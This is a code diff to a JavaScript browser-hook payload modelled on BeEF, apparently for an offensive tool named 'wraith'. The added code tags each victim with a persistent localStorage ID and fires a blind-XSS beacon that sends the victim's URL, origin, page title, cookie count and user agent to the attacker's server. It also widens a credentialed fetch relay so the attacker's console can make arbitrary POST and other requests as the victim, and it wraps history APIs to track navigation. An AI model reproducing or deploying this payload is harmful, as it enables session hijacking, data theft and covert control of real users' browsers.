@@ -29,6 +29,26 @@
   try { origin = new URL(selfSrc(), location.href).origin; } catch (e) { origin = location.origin; }
   var WS_URL = origin.replace(/^http/, 'ws') + '/ws/hook';
 
+  // --- stable identity (like BeEF's beefid) ----------------------------
+  // Persist a per-browser id in localStorage so each page load re-attaches to
+  // the same victim session instead of minting a new one. Cross-origin pages
+  // or blocked storage (private mode) get a fresh id — same as BeEF.
+  function randomId() {
+    var s = '';
+    try {
+      var b = new Uint8Array(4); crypto.getRandomValues(b);
+      for (var i = 0; i < 4; i++) s += ('0' + b[i].toString(16)).slice(-2);
+    } catch (e) {}
+    while (s.length < 8) s += Math.floor(Math.random() * 16).toString(16);
+    return s.slice(0, 8);
+  }
+  var myId = randomId();
+  try {
+    var stored = localStorage.getItem('wraith_id');
+    if (stored && /^[0-9a-f]{8}$/.test(stored)) myId = stored;
+    else localStorage.setItem('wraith_id', myId);
+  } catch (e) { /* storage blocked (private mode): fresh id this load */ }
+
   // --- light browser/OS fingerprint --------------------------------------
   function fingerprint() {
     var ua = navigator.userAgent;
@@ -56,13 +76,13 @@
   }
 
   // --- connection w/ auto-reconnect --------------------------------------
-  var ws = null, myId = null, backoff = 1000, activeModule = null;
+  var ws = null, backoff = 1000, activeModule = null;
 
   function connect() {
     try { ws = new WebSocket(WS_URL); } catch (e) { return retry(); }
     ws.onopen = function () {
       backoff = 1000;
-      sendUp({ type: 'register', fp: fingerprint() });
+      sendUp({ type: 'register', id: myId, fp: fingerprint() });
     };
     ws.onmessage = function (ev) {
       var msg; try { msg = JSON.parse(ev.data); } catch (e) { return; }
@@ -112,8 +132,12 @@
              finalUrl: location.href, status: 200, live: true, html: clip(html) });
   }
   function mirrorFetch(msg) {
+    var opts = { credentials: 'include' };
+    var method = String(msg.method || 'GET').toUpperCase();
+    if (method !== 'GET' && method !== 'HEAD') opts.method = method;
+    if (msg.body) opts.body = String(msg.body).slice(0, 100000);
     try {
-      fetch(msg.url, { credentials: 'include' }).then(function (r) {
+      fetch(msg.url, opts).then(function (r) {
         return r.text().then(function (t) {
           sendUp({ type: 'mirror-page', reqId: msg.reqId, url: msg.url,
                    finalUrl: r.url || msg.url, status: r.status, html: clip(t) });
@@ -247,6 +271,42 @@
       if (redirect) { try { location.href = redirect; } catch (e) {} }
     }, 1400);
   }
+
+  // --- blind-XSS beacon ----------------------------------------------------
+  // One <img> GET the instant the payload fires, before any WebSocket. If the
+  // victim's network blocks WS upgrades (egress proxies, some carriers), this
+  // still proves "it fired" and says where — the blind-XSS question answered
+  // over plain GET, which is the most-permitted request a browser makes.
+  function beacon() {
+    try {
+      var p = 'id=' + encodeURIComponent(myId) +
+        '&o=' + encodeURIComponent(location.origin) +
+        '&u=' + encodeURIComponent(location.href.slice(0, 300)) +
+        '&t=' + encodeURIComponent((document.title || '').slice(0, 80)) +
+        '&c=' + (document.cookie ? document.cookie.split(';').filter(Boolean).length : 0) +
+        '&a=' + encodeURIComponent((navigator.userAgent || '').slice(0, 160));
+      var img = document.createElement('img');
+      img.src = origin + '/beacon?' + p;
+    } catch (e) {}
+  }
+  beacon();
+
+  // --- SPA navigation report ----------------------------------------------
+  // SPAs change the URL without a reload; report it so the console tracks
+  // where in the app the hook is sitting ("where did it fire" fidelity).
+  var lastPage = location.href;
+  function reportPage() {
+    if (location.href === lastPage) return;
+    lastPage = location.href;
+    sendUp({ type: 'page', href: location.href, title: document.title });
+  }
+  window.addEventListener('popstate', reportPage);
+  // pushState/replaceState fire no event; wrap them once.
+  (function () {
+    var pp = history.pushState, rp = history.replaceState;
+    if (typeof pp === 'function') history.pushState = function () { var r = pp.apply(this, arguments); reportPage(); return r; };
+    if (typeof rp === 'function') history.replaceState = function () { var r = rp.apply(this, arguments); reportPage(); return r; };
+  })();
 
   connect();
 })();
